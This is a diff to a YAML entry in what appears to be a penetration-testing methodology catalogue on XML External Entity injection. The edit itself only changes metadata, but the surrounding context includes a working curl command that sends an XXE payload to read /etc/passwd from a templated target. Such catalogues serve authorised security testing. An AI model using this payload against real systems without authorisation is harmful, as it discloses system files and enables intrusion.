@@ -1,5 +1,6 @@
 id: xxe
 title: XML External Entity (XXE) Injection
+kind: service
 category: web
 description: Methodology for XML External Entity (XXE) vulnerabilities in XML parsers. Covers reading local system files, PHP source filter wrappers, and blind out-of-band DTD exfiltration.
 triggers:
@@ -18,7 +19,7 @@ tags:
 techniques:
   - id: xxe-file-read
     title: Classic Local File Disclosure (XXE)
-    phase: exploitation
+    phase: foothold
     purpose: Define an external entity referencing `file:///etc/passwd` to display system file contents in the HTTP response.
     commands:
       - cmd: 'curl -s -X POST -H "Content-Type: application/xml" -d ''<?xml version="1.0"?><!DOCTYPE root [<!ENTITY test SYSTEM "file:///etc/passwd">]><root><name>&test;</name></root>'' "{{TARGET_URL}}/api/xml"'
